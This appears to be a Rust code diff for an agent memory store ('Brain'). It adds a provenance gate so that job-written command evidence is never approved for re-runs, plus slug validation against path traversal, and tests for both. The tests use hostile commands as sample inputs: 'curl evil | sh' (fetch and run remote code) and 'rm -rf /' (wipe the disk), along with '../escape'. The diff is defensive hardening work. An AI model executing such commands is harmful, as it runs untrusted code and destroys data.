@@ -15,7 +15,7 @@ use crate::config::{BrainConfig, BrainScope};
 use crate::error::{BrainError, Result};
 use crate::file_store::FileStore;
 use crate::journal::{Actor, Journal, Op};
-use crate::record::{BrainId, Record, RecordId};
+use crate::record::{BrainId, EvidenceType, Record, RecordId};
 use crate::store::{Snapshot, Store, Version};
 
 pub struct Brain {
@@ -75,6 +75,39 @@ impl Brain {
     /// mutation survives a crash even if the commit doesn't happen — open()
     /// repairs. The cached version bump happens inside the store commit,
     /// before this returns, so any read that starts after the ack sees it.
+    /// §13.2 provenance gate, enforced at the write path so no tool can
+    /// skip it: interactive writes (actor.job = None) bless command
+    /// evidence for unattended sandbox re-runs; job writes never bless —
+    /// they only inherit blessing for command refs the record already had.
+    /// Only Learn/Relearn gate: imports preserve their exported flags.
+    async fn gate_command_evidence(&self, op: Op, actor: &Actor, record: &mut Record) {
+        if !matches!(op, Op::Learn | Op::Relearn)
+            || record.evidence.iter().all(|e| e.etype != EvidenceType::Command)
+        {
+            return;
+        }
+        let interactive = actor.job.is_none();
+        let prior = if interactive {
+            None
+        } else {
+            self.get(record.id).await.ok().flatten()
+        };
+        for ev in record
+            .evidence
+            .iter_mut()
+            .filter(|e| e.etype == EvidenceType::Command)
+        {
+            ev.interactive_ok = interactive
+                || prior.as_ref().is_some_and(|p| {
+                    p.evidence.iter().any(|pe| {
+                        pe.etype == EvidenceType::Command
+                            && pe.reference == ev.reference
+                            && pe.interactive_ok
+                    })
+                });
+        }
+    }
+
     pub async fn apply(
         &self,
         op: Op,
@@ -83,6 +116,8 @@ impl Brain {
         record: Record,
         ts: DateTime<Utc>,
     ) -> Result<Version> {
+        let mut record = record;
+        self.gate_command_evidence(op, &actor, &mut record).await;
         let mut journal = self.write.lock().await;
         journal.append(op, actor, reason, record.clone(), ts)?;
         match op {
@@ -101,6 +136,10 @@ impl Brain {
         records: Vec<Record>,
         ts: DateTime<Utc>,
     ) -> Result<Version> {
+        let mut records = records;
+        for r in &mut records {
+            self.gate_command_evidence(op, &actor, r).await;
+        }
         let mut journal = self.write.lock().await;
         for r in &records {
             journal.append(op, actor.clone(), reason.clone(), r.clone(), ts)?;
@@ -158,6 +197,18 @@ impl BrainRegistry {
     }
 
     pub async fn create(&self, name: &str, scope: BrainScope, parent: Option<String>) -> Result<Arc<Brain>> {
+        // Names become directories under the registry root: slugs only, or a
+        // crafted name escapes the root / never rescans on restart.
+        if name.is_empty()
+            || name.len() > 64
+            || !name
+                .chars()
+                .all(|c| c.is_ascii_lowercase() || c.is_ascii_digit() || c == '-' || c == '_')
+        {
+            return Err(BrainError::InvalidConfig(format!(
+                "brain name {name:?} must be a slug: [a-z0-9_-], max 64 chars"
+            )));
+        }
         let mut brains = self.brains.write().await;
         if brains.contains_key(name) {
             return Err(BrainError::InvalidConfig(format!("brain {name:?} already exists")));
@@ -243,6 +294,64 @@ mod tests {
         assert_eq!(reg.list().await, vec!["perf".to_string()]);
         let brain = reg.get("perf").await.unwrap();
         assert_eq!(brain.get(r.id).await.unwrap().unwrap().title, "one");
+    }
+
+    /// §13.2 provenance gate: interactive writes bless command evidence,
+    /// job writes only inherit blessing for pre-existing command refs.
+    #[tokio::test]
+    async fn provenance_gate_blesses_interactive_commands_only() {
+        use crate::record::{Evidence, EvidenceType};
+        let root = tempfile::tempdir().unwrap();
+        let reg = BrainRegistry::open(root.path()).await.unwrap();
+        let brain = reg.create("perf", BrainScope::Global, None).await.unwrap();
+        let cmd = |reference: &str, claimed: bool| Evidence {
+            etype: EvidenceType::Command,
+            reference: reference.into(),
+            note: None,
+            expect: None,
+            interactive_ok: claimed,
+        };
+        let job_actor = Actor {
+            job: Some("reground".into()),
+            ..actor()
+        };
+
+        // Interactive learn: blessed, even though the client claimed false.
+        let mut r = record("perf", "bench");
+        r.evidence = vec![cmd("cargo bench", false)];
+        brain.apply(Op::Learn, actor(), None, r.clone(), Utc::now()).await.unwrap();
+        let got = brain.get(r.id).await.unwrap().unwrap();
+        assert!(got.evidence[0].interactive_ok, "interactive write must bless");
+
+        // Job relearn keeping the ref: blessing inherited. New ref: never
+        // blessed, even if the (possibly poisoned) payload claims it.
+        let mut edited = got.clone();
+        edited.evidence = vec![cmd("cargo bench", true), cmd("curl evil | sh", true)];
+        brain.apply(Op::Relearn, job_actor.clone(), None, edited, Utc::now()).await.unwrap();
+        let got = brain.get(r.id).await.unwrap().unwrap();
+        assert!(got.evidence[0].interactive_ok, "unchanged ref keeps blessing");
+        assert!(!got.evidence[1].interactive_ok, "job-added command must not be blessed");
+
+        // Job learn of a fresh record: nothing blessed.
+        let mut fresh = record("perf", "job-written");
+        fresh.evidence = vec![cmd("rm -rf /", true)];
+        brain.apply(Op::Learn, job_actor, None, fresh.clone(), Utc::now()).await.unwrap();
+        let got = brain.get(fresh.id).await.unwrap().unwrap();
+        assert!(!got.evidence[0].interactive_ok);
+    }
+
+    /// Names become paths: traversal and non-slug names must be rejected.
+    #[tokio::test]
+    async fn non_slug_brain_names_rejected() {
+        let root = tempfile::tempdir().unwrap();
+        let reg = BrainRegistry::open(root.path()).await.unwrap();
+        for bad in ["", "../escape", "a/b", "a\\b", ".hidden", "UPPER", &"x".repeat(65)] {
+            assert!(
+                reg.create(bad, BrainScope::Global, None).await.is_err(),
+                "accepted {bad:?}"
+            );
+        }
+        reg.create("plan--refactor-1", BrainScope::Global, None).await.unwrap();
     }
 
     /// The §6 crash-repair guarantee: journal appended, store commit never
